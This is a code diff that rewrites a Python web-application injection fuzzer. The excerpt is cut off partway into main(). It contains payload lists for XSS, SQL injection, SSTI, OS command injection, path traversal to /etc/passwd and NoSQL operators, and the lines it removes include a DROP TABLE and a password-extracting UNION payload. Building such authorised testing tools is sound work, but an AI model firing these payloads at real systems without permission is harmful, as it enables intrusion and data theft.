@@ -1,516 +1,432 @@
 """
-TOOL 5  -- Input Fuzzer (Web Applications)
+Input Fuzzer for Web Applications (v2)
 ========================================
-A production-quality CLI tool for safe, low-noise input fuzzing of web
-applications. Sends curated payload sets for XSS, SQL Injection, SSTI,
-path traversal, and command injection  -- then analyzes responses for
-reflection, error signatures, status anomalies, and timing differences.
+Low-noise, evidence-based injection testing for XSS, SQL injection, SSTI,
+path traversal, OS command injection and NoSQL operator injection.
 
-What fuzzing is (interview-ready):
-  Fuzzing is systematic input variation designed to trigger unexpected
-  behavior. For web apps it helps identify unsanitized input handling,
-  error leakage, or reflection of user-controlled data in responses.
+Why this tool exists (security reasoning):
+  Injection is still in the OWASP Top 10 (A03:2021 / A05:2025). The hard part
+  of fuzzing is not sending payloads, it is NOT crying wolf. v1 reported SSTI
+  whenever a page contained "49" and command injection whenever the word
+  "vulnerable" was echoed back -- i.e. on every search page. It also shipped
+  destructive (DROP TABLE) and data-extracting (UNION ... password) payloads.
+  v2 rules:
+    - Every signal must be ABSENT from the baseline response.
+    - Evaluation markers use a product that cannot appear by accident
+      (1337*7331 = 9801547) and is never present in the payload text itself.
+    - XSS uses a unique random canary and checks WHICH special characters come
+      back unencoded and in WHAT context (HTML body, attribute, script, JSON).
+    - Time-based findings are re-tested (delay vs. control, twice) before reporting.
+    - Payloads are read-only probes: no DROP/DELETE/UPDATE, no data extraction.
 
-Why reflection != vulnerability:
-  Reflection is a signal, not proof. If output is contextually encoded
-  (e.g., HTML-entity-encoded inside an attribute), XSS may not be
-  exploitable. Similarly, a SQL error string may come from a sanitized
-  layer that catches and logs the error safely.
+Features:
+  - GET query, POST form, POST JSON (--json), custom headers/cookies, base params
+  - Categories: xss, sqli (error, boolean-differential, time), ssti, path, cmdi, nosql
+  - DBMS error fingerprints (MySQL, PostgreSQL, MSSQL, Oracle, SQLite) diffed vs. baseline
+  - WAF/blocking detection; --delay and --max-requests for polite testing
+  - JSON report; exit code 1 if any HIGH finding
 
-False-positive scenarios:
-  - Search UIs that intentionally echo the query term.
-  - WAFs that inject the blocked payload into a "request denied" page.
-  - Debug/error pages that display the raw request for developers.
-
-Usage examples:
-  python input_fuzzer.py --url https://example.com/search --param q --payload-type xss
-  python input_fuzzer.py --url https://example.com/login --method POST --param username --payload-type sqli
-  python input_fuzzer.py --url https://example.com/api --param q --payload-type all
-  python input_fuzzer.py --url https://example.com/search --param q --payload-type xss --param q2 --payload-file custom.txt
-  python input_fuzzer.py --url https://example.com/search --param q --payload-type xss --output-json report.json
-
-Sample output:
-------------------------------------------------
-=== Input Fuzzer ===
-  Target  : https://example.com/search
-  Method  : GET
-  Params  : q
-  Category: xss
-  Baseline: 200 (1523 bytes, 45ms)
-
-[HIGH] XSS reflection in HTML attribute: "'><img src=x onerror=alert(1)>  ->  param "q" (200, 1580 bytes)
-[MED]  XSS reflection in body: <script>alert(1)</script>  ->  param "q" (200, 1567 bytes)
-[LOW]  WAF / blocking detected: <svg/onload=alert(1)>  ->  param "q" (403, 0 bytes)
-[MED]  SQL error signature: ' OR '1'='1  ->  param "q" (500, "You have an error in your SQL syntax")
-[LOW]  Response time anomaly: ' OR SLEEP(2)--  ->  param "q" (200, 2340ms vs baseline 45ms)
-
-Summary: 3 potential issues, 1 WAF block, 1 timing anomaly
+Usage:
+  python input_fuzzer.py --url "https://app.test/search" --param q
+  python input_fuzzer.py --url https://app.test/item --param id --types sqli --base "id=1"
+  python input_fuzzer.py --url https://app.test/api/find --method POST --json --param name --types nosql,sqli
+  python input_fuzzer.py --url https://app.test/view --param file --types path -H "Cookie: s=..."
+  python input_fuzzer.py --url https://app.test/search --param q --payload-file extra.txt --output-json r.json
 
 Limitations:
-  - This tool does NOT exploit or confirm vulnerabilities.
-  - Time-based detection depends on network jitter; high-latency targets cause FPs.
-  - Custom payloads should be non-destructive.
+  - Black-box heuristics: absence of a finding is not proof of safety
+    (blind/second-order/stored issues, DOM XSS and auth-gated sinks are missed).
+  - Boolean/time tests can be skewed by caching, load balancers and jitter.
+  - No crawling: you choose the endpoint and parameters.
+  - Use only against systems you are authorised to test.
 """
 
 from __future__ import annotations
 
 import argparse
-import html
+import difflib
 import json
 import re
-import ssl
+import secrets
+import statistics
+import sys
 import time
 import urllib.error
 import urllib.parse
 import urllib.request
-from dataclasses import dataclass, asdict
+from dataclasses import asdict, dataclass
 from typing import Dict, List, Optional, Tuple
 
+MARK = "9801547"                       # 1337 * 7331
+EXPR_PAYLOADS = {
+    "ssti": ["{{1337*7331}}", "${1337*7331}", "<%= 1337*7331 %>", "#{1337*7331}", "*{1337*7331}",
+             "{{=1337*7331}}", "{1337*7331}", "${{1337*7331}}", "@(1337*7331)"],
+    "cmdi": [";echo $((1337*7331))", "|echo $((1337*7331))", "$(echo $((1337*7331)))", "`echo $((1337*7331))`",
+             "\necho $((1337*7331))", "& set /a 1337*7331", "| set /a 1337*7331", "&& expr 1337 \\* 7331"],
+}
+SQL_ERRORS = {
+    "MySQL/MariaDB": [r"You have an error in your SQL syntax", r"mysql_fetch", r"MySqlException",
+                      r"Warning: mysqli?_", r"check the manual that corresponds to your (MySQL|MariaDB)"],
+    "PostgreSQL": [r"PG::SyntaxError", r"PSQLException", r"syntax error at or near", r"unterminated quoted string",
+                   r"pg_query\(\)"],
+    "MSSQL": [r"Unclosed quotation mark after the character string", r"Microsoft OLE DB Provider for SQL Server",
+              r"SqlException", r"Incorrect syntax near"],
+    "Oracle": [r"ORA-0\d{4}", r"quoted string not properly terminated", r"oracle\.jdbc"],
+    "SQLite": [r"SQLITE_ERROR", r"sqlite3\.OperationalError", r"unrecognized token:", r"near \".*\": syntax error"],
+    "Generic": [r"SQLSTATE\[", r"ODBC.*Driver", r"JDBC.*Exception", r"Hibernate.*Exception"],
+}
+SQL_ERROR_PROBES = ["'", "\"", "')", "\\", "'||'", "1'\""]
+SQL_BOOL = [("' AND '1'='1", "' AND '1'='2"), ("\" AND \"1\"=\"1", "\" AND \"1\"=\"2"),
+            (" AND 1=1", " AND 1=2"), ("' OR '1'='1' -- -", "' AND '1'='2' -- -")]
+SQL_TIME = [("' AND SLEEP({d})-- -", "MySQL"), ("' AND 1=(SELECT 1 FROM pg_sleep({d}))-- -", "PostgreSQL"),
+            ("'; WAITFOR DELAY '0:0:{d}'-- -", "MSSQL"), (" AND SLEEP({d})", "MySQL (numeric)"),
+            ("1;SELECT pg_sleep({d})", "PostgreSQL (stacked)")]
+CMD_TIME = [(";sleep {d}", "unix"), ("|sleep {d}", "unix"), ("$(sleep {d})", "unix"), ("& ping -n {n} 127.0.0.1 &", "windows")]
+PATH_PAYLOADS = ["../../../../../../../../etc/passwd", "....//....//....//....//....//etc/passwd",
+                 "..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd", "%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd",
+                 "/etc/passwd", "file:///etc/passwd", "..\\..\\..\\..\\..\\..\\windows\\win.ini",
+                 "C:\\Windows\\win.ini", "../../../../../../etc/passwd%00.png"]
+PATH_SIGS = [(r"root:[x*]?:0:0:", "/etc/passwd"), (r"\[fonts\]|; for 16-bit app support", "win.ini"),
+             (r"\[boot loader\]", "boot.ini")]
+XSS_TEMPLATES = ["{c}<>\"'`", "<{c}>", "\"><{c}>", "'><{c}>", "</script><{c}>", "javascript:{c}"]
+NOSQL_FORM = ["[$ne]", "[$gt]", "[$regex]"]
+WAF_SIGS = [r"cloudflare", r"access denied", r"request rejected", r"mod_security|modsecurity", r"incapsula",
+            r"akamai", r"blocked by", r"web application firewall", r"aws ?waf", r"sucuri"]
 
-# ---------------------------------------------------------------------------
-# Data model
-# ---------------------------------------------------------------------------
+
 @dataclass
 class Finding:
-    """A single fuzzing observation with severity and context."""
-    level: str          # LOW / MED / HIGH
-    category: str       # xss / sqli / ssti / path / cmdi / timing / waf
-    message: str
+    severity: str
+    category: str
     param: str
     payload: str
-    status_code: int
-    response_ms: int
+    title: str
+    evidence: str
 
 
-# ---------------------------------------------------------------------------
-# Payload sets  -- curated, non-destructive, interview-explainable
-# ---------------------------------------------------------------------------
-# Why these specific payloads:
-# - XSS: cover script tags, event handlers, SVG, and polyglot patterns.
-# - SQLi: cover string-based, numeric, UNION, error-based, and time-based.
-# - SSTI: Jinja2/Twig/Freemarker expressions that evaluate to known values.
-# - Path traversal: relative paths that target common OS files.
-# - Command injection: backtick/pipe patterns that delay or echo.
-
-XSS_PAYLOADS = [
-    '<script>alert(1)</script>',
-    "\"'><img src=x onerror=alert(1)>",
-    '<svg/onload=alert(1)>',
-    "javascript:alert(1)",
-    '"><script>alert(String.fromCharCode(88,83,83))</script>',
-    "'-alert(1)-'",
-    '<img src=x onerror=prompt(1)>',
-    '<body onload=alert(1)>',
-    # Advanced XSS payloads
-    '<details/open/ontoggle=alert(1)>',
-    '<marquee onstart=alert(1)>',
-    '<math><mtext><table><mglyph><style><!--</style><img src=x onerror=alert(1)>',
-    '" autofocus onfocus=alert(1) x="',
-    '\'">' + '<iframe src=javascript:alert(1)>',
-    # DOM XSS probes
-    '#<script>alert(1)</script>',
-    'javascript:/*--></title></style></textarea></script><svg/onload=alert(1)//>',
-]
-
-SQLI_PAYLOADS = [
-    # Error-based
-    "' OR '1'='1",
-    '" OR "1"="1',
-    "' AND EXTRACTVALUE(1,CONCAT(0x7e,VERSION()))--",
-    "' AND UPDATEXML(1,CONCAT(0x7e,VERSION()),1)--",
-    "' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(VERSION(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--",
-    # Boolean-based blind
-    "1' AND 1=1--",
-    "1' AND 1=2--",
-    "1' AND SUBSTRING(@@version,1,1)='5'--",
-    "1 AND 1=1",
-    "1 AND 1=2",
-    # Union-based
-    "' UNION SELECT NULL--",
-    "' UNION SELECT NULL,NULL--",
-    "' UNION SELECT NULL,NULL,NULL--",
-    "' UNION ALL SELECT 1,2,3--",
-    "1' UNION SELECT username,password FROM users--",
-    # Time-based blind
-    "' OR SLEEP(2)--",
-    "1; WAITFOR DELAY '0:0:2'--",
-    "' OR BENCHMARK(5000000,SHA1('test'))--",
-    "1' AND (SELECT * FROM (SELECT SLEEP(2))a)--",
-    # Stacked queries
-    "'; DROP TABLE test--",
-    "1; SELECT pg_sleep(2)--",
-    # Database fingerprinting
-    "' AND @@version--",
-    "' AND version()--",
-    "' AND sqlite_version()--",
-]
-
-SSTI_PAYLOADS = [
-    "{{7*7}}",           # Jinja2 / Twig -> should render "49"
-    "${7*7}",            # Freemarker
-    "#{7*7}",            # Ruby ERB / Java EL
-    "<%= 7*7 %>",        # ERB
-    "{{constructor.constructor('return 1')()}}",  # Prototype pollution hint
-]
-
-PATH_TRAVERSAL_PAYLOADS = [
-    "../../../../etc/passwd",
-    "..\\..\\..\\..\\windows\\win.ini",
-    "....//....//....//etc/passwd",
-    "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
-]
-
-CMDI_PAYLOADS = [
-    "; echo vulnerable",
-    "| echo vulnerable",
-    "`echo vulnerable`",
-    "$(echo vulnerable)",
-    # Advanced command injection
-    "; id",
-    "| id",
-    "; whoami",
-    "| whoami",
-    "& echo vulnerable &",        # Windows cmd chaining
-    "; cat /etc/passwd",
-    "| type C:\\windows\\win.ini",  # Windows
-    "$(sleep 2)",                  # Time-based detection
-    "`sleep 2`",                   # Backtick time-based
-    "; ping -c 2 127.0.0.1",      # Network-based detection
-    "\n echo vulnerable",          # Newline injection
-    "a]| echo vulnerable",         # Array parameter injection
-]
-
-PAYLOAD_MAP: Dict[str, List[str]] = {
-    "xss": XSS_PAYLOADS,
-    "sqli": SQLI_PAYLOADS,
-    "ssti": SSTI_PAYLOADS,
-    "path": PATH_TRAVERSAL_PAYLOADS,
-    "cmdi": CMDI_PAYLOADS,
-}
+@dataclass
+class Resp:
+    status: int
+    body: str
+    ms: float
+    ctype: str
 
 
-# ---------------------------------------------------------------------------
-# SQL error signatures  -- database-specific strings that indicate unhandled
-# SQL errors. These are strong signals (not proof) of injection points.
-# ---------------------------------------------------------------------------
-_SQL_ERROR_PATTERNS = [
-    re.compile(r"you have an error in your sql syntax", re.I),
-    re.compile(r"unclosed quotation mark", re.I),
-    re.compile(r"quoted string not properly terminated", re.I),
-    re.compile(r"ORA-\d{5}", re.I),                     # Oracle
-    re.compile(r"PG::SyntaxError", re.I),                # PostgreSQL
-    re.compile(r"microsoft.*odbc.*driver", re.I),        # MSSQL ODBC
-    re.compile(r"sqlite3\.OperationalError", re.I),      # SQLite
-    re.compile(r"sql.*syntax.*error", re.I),             # generic
-]
+class Target:
+    def __init__(self, a: argparse.Namespace):
+        self.url, self.method, self.json_mode = a.url, a.method.upper(), a.json
+        self.timeout, self.delay, self.max = a.timeout, a.delay, a.max_requests
+        self.count = 0
+        self.headers = {"User-Agent": a.user_agent}
+        for h in a.header or []:
+            k, _, v = h.partition(":")
+            self.headers[k.strip()] = v.strip()
+        self.base: Dict[str, object] = {}
+        if a.base:
+            if a.json:
+                self.base = json.loads(a.base)
+            else:
+                self.base = dict(urllib.parse.parse_qsl(a.base, keep_blank_values=True))
+        q = dict(urllib.parse.parse_qsl(urllib.parse.urlsplit(a.url).query, keep_blank_values=True))
+        if self.method == "GET":
+            self.base = {**q, **self.base}
+            self.url = urllib.parse.urlunsplit(urllib.parse.urlsplit(a.url)._replace(query=""))
 
-# Path traversal success indicators
-_PATH_SIGNATURES = [
-    re.compile(r"root:.*:0:0:", re.I),                   # /etc/passwd
-    re.compile(r"\[extensions\]", re.I),                  # win.ini
-]
-
-# SSTI success: the expression 7*7 evaluated to 49
-_SSTI_MARKER = "49"
-
-# Command injection success
-_CMDI_MARKER = "vulnerable"
-
-
-# ---------------------------------------------------------------------------
-# HTTP helpers
-# ---------------------------------------------------------------------------
-_SSL_CTX = ssl.create_default_context()
-
-
-def _send_request(
-    url: str,
-    method: str,
-    params: Dict[str, str],
-    user_agent: str,
-    timeout: int,
-) -> Tuple[int, str, int]:
-    """Send GET or POST and return (status, body, elapsed_ms).
-
-    Why we measure time: response-time anomalies are a signal for
-    time-based blind injection (e.g., SLEEP / WAITFOR DELAY).
-    """
-    handler = urllib.request.HTTPSHandler(context=_SSL_CTX)
-    opener = urllib.request.build_opener(handler)
-
-    if method == "GET":
-        query = urllib.parse.urlencode(params)
-        sep = "&" if "?" in url else "?"
-        full_url = url + sep + query
-        req = urllib.request.Request(full_url, method="GET")
-    else:
-        data = urllib.parse.urlencode(params).encode("utf-8")
-        req = urllib.request.Request(url, data=data, method="POST")
-        req.add_header("Content-Type", "application/x-www-form-urlencoded")
-
-    req.add_header("User-Agent", user_agent)
-
-    start = time.monotonic()
-    try:
-        with opener.open(req, timeout=timeout) as resp:
-            body = resp.read(512_000).decode("utf-8", errors="ignore")
-            elapsed = int((time.monotonic() - start) * 1000)
-            return resp.status, body, elapsed
-    except urllib.error.HTTPError as e:
-        body = e.read().decode("utf-8", errors="ignore") if e.fp else ""
-        elapsed = int((time.monotonic() - start) * 1000)
-        return e.code, body, elapsed
-    except Exception:
-        elapsed = int((time.monotonic() - start) * 1000)
-        return 0, "", elapsed
+    def send(self, param: str, value: object, raw_key: Optional[str] = None) -> Resp:
+        if self.max and self.count >= self.max:
+            raise RuntimeError("--max-requests reached")
+        self.count += 1
+        if self.delay:
+            time.sleep(self.delay)
+        params = dict(self.base)
+        if raw_key:
+            params.pop(param, None)
+            params[raw_key] = value
+        else:
+            params[param] = value
+        url, data, hdr = self.url, None, dict(self.headers)
+        if self.method == "GET":
+            url += "?" + urllib.parse.urlencode(params, doseq=True)
+        elif self.json_mode:
+            data, hdr["Content-Type"] = json.dumps(params).encode(), "application/json"
+        else:
+            data = urllib.parse.urlencode(params, doseq=True).encode()
+            hdr["Content-Type"] = "application/x-www-form-urlencoded"
+        req = urllib.request.Request(url, data=data, headers=hdr, method=self.method)
+        t0 = time.perf_counter()
+        try:
+            with urllib.request.urlopen(req, timeout=self.timeout) as r:
+                body, status, ct = r.read(2_000_000), r.status, r.headers.get("Content-Type", "")
+        except urllib.error.HTTPError as e:
+            body, status, ct = e.read(2_000_000), e.code, e.headers.get("Content-Type", "")
+        except (urllib.error.URLError, TimeoutError, OSError):
+            return Resp(0, "", (time.perf_counter() - t0) * 1000, "")
+        return Resp(status, body.decode("utf-8", "replace"), (time.perf_counter() - t0) * 1000, ct)
 
 
-# ---------------------------------------------------------------------------
-# Baseline capture
-# ---------------------------------------------------------------------------
-def capture_baseline(
-    url: str, method: str, param: str, user_agent: str, timeout: int
-) -> Tuple[int, int, int]:
-    """Send a benign request to establish normal behavior.
-
-    Returns (status, body_length, elapsed_ms).
-    Why: comparing fuzzed responses against a baseline lets us detect
-    anomalies (status changes, size deltas, timing spikes).
-    """
-    status, body, elapsed = _send_request(
-        url, method, {param: "baseline_test_value"}, user_agent, timeout
-    )
-    return status, len(body), elapsed
+def similarity(a: str, b: str) -> float:
+    if a == b:
+        return 1.0
+    return difflib.SequenceMatcher(None, a[:20000], b[:20000], autojunk=False).quick_ratio()
 
 
-# ---------------------------------------------------------------------------
-# Fuzzing + analysis
-# ---------------------------------------------------------------------------
-def fuzz_param(
-    url: str,
-    method: str,
-    param: str,
-    payloads: List[str],
-    category: str,
-    user_agent: str,
-    timeout: int,
-    baseline_status: int,
-    baseline_ms: int,
-) -> List[Finding]:
-    """Fuzz a single parameter and analyze responses.
+def waf_blocked(r: Resp, base: Resp) -> bool:
+    return (r.status in (403, 406, 429, 501) and base.status not in (403, 406, 429, 501)) or \
+        any(re.search(p, r.body, re.I) and not re.search(p, base.body, re.I) for p in WAF_SIGS)
 
-    Detection signals:
-    1. Reflection  -- payload appears in response body (XSS, SSTI).
-    2. Error signature  -- database error strings (SQLi).
-    3. Content match  -- known file contents (path traversal) or eval result (SSTI).
-    4. Status anomaly  -- 500 where baseline was 200, or 403 (WAF block).
-    5. Timing anomaly  -- response significantly slower than baseline (blind SQLi).
-    """
-    findings: List[Finding] = []
 
-    for payload in payloads:
-        status, body, elapsed = _send_request(url, method, {param: payload}, user_agent, timeout)
-        if status == 0:
-            continue
+def sql_error(body: str, baseline: str) -> Optional[Tuple[str, str]]:
+    for dbms, pats in SQL_ERRORS.items():
+        for p in pats:
+            m = re.search(p, body, re.I)
+            if m and not re.search(p, baseline, re.I):
+                return dbms, m.group(0)
+    return None
 
-        body_unescaped = html.unescape(body)
 
-        # --- WAF / blocking detection ---
-        if status == 403 and baseline_status != 403:
-            findings.append(Finding(
-                "LOW", "waf",
-                f"WAF / blocking detected: {payload}",
-                param, payload, status, elapsed,
-            ))
-            continue
+def xss_context(body: str, canary: str, prefix: str = "") -> List[Tuple[str, str]]:
+    """Return (context, following-chars) for each reflection of the canary.
+    Context is judged from the text BEFORE our payload (its own '<' must not count)."""
+    out = []
+    for m in re.finditer(re.escape(canary), body):
+        start = m.start()
+        if prefix and body[start - len(prefix):start] == prefix:
+            start -= len(prefix)
+        before = body[:start]
+        after = body[m.end():m.end() + 6]
+        if before.rfind("<script") > before.rfind("</script"):
+            ctx = "script"
+        elif before.rfind("<") > before.rfind(">"):
+            ctx = "attribute"
+        else:
+            ctx = "html"
+        out.append((ctx, after))
+    return out
 
-        # --- XSS reflection with context ---
-        if category == "xss" and (payload in body or payload in body_unescaped):
-            # Determine reflection context for severity
-            sev = "MED"
-            ctx = "body"
-            if re.search(
-                rf'(?:value|href|src|action)\s*=\s*["\'][^"\']*{re.escape(payload)}',
-                body, re.I,
-            ):
-                sev, ctx = "HIGH", "HTML attribute"
-            elif re.search(
-                rf'<script[^>]*>.*?{re.escape(payload)}.*?</script>',
-                body, re.I | re.S,
-            ):
-                sev, ctx = "HIGH", "JavaScript block"
 
-            findings.append(Finding(
-                sev, "xss",
-                f"XSS reflection in {ctx}: {payload}",
-                param, payload, status, elapsed,
-            ))
+class Fuzzer:
+    def __init__(self, t: Target, types: List[str], time_delay: int, extra: List[str]):
+        self.t, self.types, self.d, self.extra = t, types, time_delay, extra
+        self.findings: List[Finding] = []
+        self.blocked = 0
 
-        # --- SQL error signatures ---
-        if category == "sqli":
-            for pattern in _SQL_ERROR_PATTERNS:
-                m = pattern.search(body)
-                if m:
-                    findings.append(Finding(
-                        "MED", "sqli",
-                        f'SQL error signature: {payload} -> "{m.group()}"',
-                        param, payload, status, elapsed,
-                    ))
+    def add(self, sev: str, cat: str, param: str, payload: str, title: str, ev: str) -> None:
+        self.findings.append(Finding(sev, cat, param, payload, title, ev[:200]))
+
+    def baseline(self, param: str) -> Tuple[Resp, float]:
+        val = str(self.t.base.get(param, "fuzz"))
+        rs = [self.t.send(param, val) for _ in range(3)]
+        return rs[0], statistics.median(r.ms for r in rs)
+
+    def run(self, param: str) -> None:
+        base, base_ms = self.baseline(param)
+        if base.status == 0:
+            print(f"  [!] Baseline request failed for {param}; skipping")
+            return
+        stable = similarity(base.body, self.t.send(param, str(self.t.base.get(param, "fuzz"))).body)
+        print(f"  Param '{param}': baseline HTTP {base.status}, {len(base.body)} bytes, "
+              f"{base_ms:.0f} ms median, self-similarity {stable:.2f}")
+        orig = str(self.t.base.get(param, "1"))
+        for cat in self.types:
+            getattr(self, "t_" + cat)(param, orig, base, base_ms, stable)
+        for p in self.extra:
+            r = self.t.send(param, orig + p)
+            e = sql_error(r.body, base.body)
+            if e:
+                self.add("MEDIUM", "custom", param, p, f"{e[0]} error after custom payload", e[1])
+            if MARK in r.body and MARK not in base.body and MARK not in p:
+                self.add("HIGH", "custom", param, p, "Expression evaluated (marker 9801547 present)", "")
+
+    # -- categories -----------------------------------------------------------
+    def t_xss(self, param, orig, base, _ms, _st):
+        for tpl in XSS_TEMPLATES:
+            c = "fz" + secrets.token_hex(4)
+            p = tpl.format(c=c)
+            r = self.t.send(param, p)
+            if waf_blocked(r, base):
+                self.blocked += 1
+                continue
+            if c not in r.body:
+                continue
+            json_ct = "json" in r.ctype.lower()
+            for ctx, after in xss_context(r.body, c, tpl.split("{c}")[0]):
+                raw_tag = f"<{c}>" in r.body
+                if json_ct:
+                    self.add("INFO", "xss", param, p, "Reflected in JSON response (not directly exploitable "
+                             "unless rendered as HTML)", f"Content-Type {r.ctype}")
                     break
+                if raw_tag:
+                    self.add("HIGH", "xss", param, p, f"Unencoded HTML tag injection ({ctx} context)",
+                             f"<{c}> reflected verbatim, Content-Type {r.ctype or '?'}")
+                    return
+                if ctx == "attribute" and any(q in after for q in "\"'"):
+                    self.add("HIGH", "xss", param, p, "Attribute breakout: quote reflected unencoded", f"...{c}{after}")
+                    return
+                if ctx == "script" and any(q in after for q in "\"'`"):
+                    self.add("HIGH", "xss", param, p, "JavaScript string breakout in <script>", f"...{c}{after}")
+                    return
+                if tpl.startswith("javascript:") and re.search(r"(href|src|action)\s*=\s*[\"']?javascript:" + c, r.body, re.I):
+                    self.add("HIGH", "xss", param, p, "javascript: URL injected into link/src attribute", "")
+                    return
+            else:
+                continue
+        # Plain reflection without dangerous chars is informational only
+        c = "fz" + secrets.token_hex(4)
+        if c in self.t.send(param, c).body:
+            if not any(f.category == "xss" and f.param == param for f in self.findings):
+                self.add("INFO", "xss", param, c, "Input reflected, but special characters were encoded", "")
 
-            # Status anomaly (500 on SQLi payload where baseline was 200)
-            if status >= 500 and baseline_status < 500:
-                findings.append(Finding(
-                    "MED", "sqli",
-                    f"Server error on SQLi payload: {payload} -> {status}",
-                    param, payload, status, elapsed,
-                ))
+    def t_sqli(self, param, orig, base, base_ms, stable):
+        for p in SQL_ERROR_PROBES:
+            r = self.t.send(param, orig + p)
+            if waf_blocked(r, base):
+                self.blocked += 1
+                continue
+            e = sql_error(r.body, base.body)
+            if e:
+                self.add("HIGH", "sqli", param, orig + p, f"{e[0]} error message triggered (error-based SQLi likely)", e[1])
+                break
+        # Boolean differential: TRUE ~ baseline, FALSE differs, and twice consistent
+        if stable > 0.98:
+            for t_p, f_p in SQL_BOOL:
+                rt, rf = self.t.send(param, orig + t_p), self.t.send(param, orig + f_p)
+                if rt.status == 0 or rf.status == 0:
+                    continue
+                st, sf = similarity(base.body, rt.body), similarity(base.body, rf.body)
+                if st > 0.97 and sf < 0.9 and rt.status == base.status:
+                    rt2, rf2 = self.t.send(param, orig + t_p), self.t.send(param, orig + f_p)
+                    if similarity(base.body, rt2.body) > 0.97 and similarity(base.body, rf2.body) < 0.9:
+                        self.add("HIGH", "sqli", param, f"{t_p} / {f_p}", "Boolean-based SQLi: true/false conditions "
+                                 "change the response", f"similarity true={st:.2f} false={sf:.2f}")
+                        break
+        self._timing(param, orig, base_ms, SQL_TIME, "sqli", "Time-based SQLi")
 
-        # --- SSTI evaluation ---
-        if category == "ssti" and _SSTI_MARKER in body and _SSTI_MARKER not in payload:
-            # 49 in body but not in payload means expression was evaluated
-            findings.append(Finding(
-                "HIGH", "ssti",
-                f"SSTI expression evaluated: {payload} -> response contains '{_SSTI_MARKER}'",
-                param, payload, status, elapsed,
-            ))
+    def _timing(self, param, orig, base_ms, payloads, cat, label):
+        if not self.d:
+            return
+        for tpl, flavour in payloads:
+            p = orig + tpl.format(d=self.d, n=self.d + 1)
+            r1 = self.t.send(param, p)
+            if r1.ms < base_ms + self.d * 900:
+                continue
+            ctrl = self.t.send(param, orig + tpl.format(d=0, n=1))
+            r2 = self.t.send(param, p)
+            if r2.ms >= base_ms + self.d * 900 and ctrl.ms < base_ms + self.d * 500:
+                self.add("HIGH", cat, param, p, f"{label} ({flavour}): delay reproduced",
+                         f"{r1.ms:.0f}/{r2.ms:.0f} ms with delay vs {ctrl.ms:.0f} ms control, baseline {base_ms:.0f} ms")
+                return
 
-        # --- Path traversal ---
-        if category == "path":
-            for sig in _PATH_SIGNATURES:
-                if sig.search(body):
-                    findings.append(Finding(
-                        "HIGH", "path",
-                        f"Path traversal success indicator: {payload}",
-                        param, payload, status, elapsed,
-                    ))
-                    break
+    def _expr(self, param, orig, base, cat, title):
+        if MARK in base.body:
+            print(f"  [!] Baseline already contains {MARK}; skipping {cat} marker tests")
+            return
+        for p in EXPR_PAYLOADS[cat]:
+            for val in (p, orig + p):
+                r = self.t.send(param, val)
+                if waf_blocked(r, base):
+                    self.blocked += 1
+                    continue
+                if MARK in r.body:
+                    self.add("HIGH", cat, param, val, title, f"'{MARK}' (=1337*7331) appeared in response")
+                    return
 
-        # --- Command injection ---
-        if category == "cmdi" and _CMDI_MARKER in body:
-            findings.append(Finding(
-                "HIGH", "cmdi",
-                f"Command injection echo detected: {payload}",
-                param, payload, status, elapsed,
-            ))
+    def t_ssti(self, param, orig, base, _ms, _st):
+        self._expr(param, orig, base, "ssti", "Server-side template injection: expression evaluated")
 
-        # --- Timing anomaly (blind injection hint) ---
-        # Why 1500ms threshold: accounts for normal network jitter while
-        # catching SLEEP(2)/WAITFOR DELAY injections.
-        if elapsed > baseline_ms + 1500:
-            findings.append(Finding(
-                "LOW", "timing",
-                f"Response time anomaly: {payload} -> {elapsed}ms (baseline {baseline_ms}ms)",
-                param, payload, status, elapsed,
-            ))
+    def t_cmdi(self, param, orig, base, base_ms, _st):
+        self._expr(param, orig, base, "cmdi", "OS command injection: shell arithmetic evaluated")
+        if not any(f.category == "cmdi" and f.param == param for f in self.findings):
+            self._timing(param, orig, base_ms, CMD_TIME, "cmdi", "Blind OS command injection")
 
-    return findings
+    def t_path(self, param, orig, base, _ms, _st):
+        for p in PATH_PAYLOADS:
+            r = self.t.send(param, p)
+            for sig, name in PATH_SIGS:
+                if re.search(sig, r.body) and not re.search(sig, base.body):
+                    self.add("HIGH", "path", param, p, f"Path traversal / file read: {name} contents returned",
+                             re.search(sig, r.body).group(0))
+                    return
+
+    def t_nosql(self, param, orig, base, _ms, stable):
+        rnd = self.t.send(param, "zz" + secrets.token_hex(6))
+        tests = []
+        if self.t.json_mode:
+            tests = [({"$ne": "zz" + secrets.token_hex(4)}, None), ({"$gt": ""}, None), ({"$regex": ".*"}, None)]
+        else:
+            tests = [("zz", f"{param}{op}") for op in NOSQL_FORM]
+        for val, raw in tests:
+            r = self.t.send(param, val, raw_key=raw)
+            if r.status == 0 or r.status >= 500:
+                continue
+            # Operator accepted AND behaves like "match anything", unlike a random literal
+            if similarity(r.body, rnd.body) < 0.85 and (r.status != rnd.status or len(r.body) > len(rnd.body) * 1.2):
+                self.add("MEDIUM", "nosql", param, json.dumps(val) if raw is None else f"{raw}={val}",
+                         "NoSQL operator changed the result vs. a random value (possible operator injection)",
+                         f"status {rnd.status}->{r.status}, {len(rnd.body)}->{len(r.body)} bytes")
+                return
 
 
-# ---------------------------------------------------------------------------
-# Output
-# ---------------------------------------------------------------------------
-def _print_findings(findings: List[Finding]) -> None:
-    severity_order = {"HIGH": 0, "MED": 1, "LOW": 2}
-    findings.sort(key=lambda f: severity_order.get(f.level, 9))
-
-    for f in findings:
-        print(f"  [{f.level:4s}] {f.message}  ->  param \"{f.param}\" ({f.status_code}, {f.response_ms}ms)")
-
-
-def _findings_to_json(findings: List[Finding]) -> List[dict]:
-    return [asdict(f) for f in findings]
-
-
-# ---------------------------------------------------------------------------
-# CLI / main
-# ---------------------------------------------------------------------------
 def main() -> None:
-    parser = argparse.ArgumentParser(
-        description="Safe input fuzzer  -- reflection, error, and timing analysis (no exploitation)",
-    )
-    parser.add_argument("--url", required=True, help="Target URL")
-    parser.add_argument("--method", choices=["GET", "POST"], default="GET", help="HTTP method")
-    parser.add_argument("--param", required=True, action="append", dest="params",
-                        help="Parameter(s) to fuzz (repeat for multiple)")
-    parser.add_argument("--payload-type", choices=["xss", "sqli", "ssti", "path", "cmdi", "all"],
-                        required=True, help="Payload category")
-    parser.add_argument("--payload-file", help="File with custom payloads (one per line)")
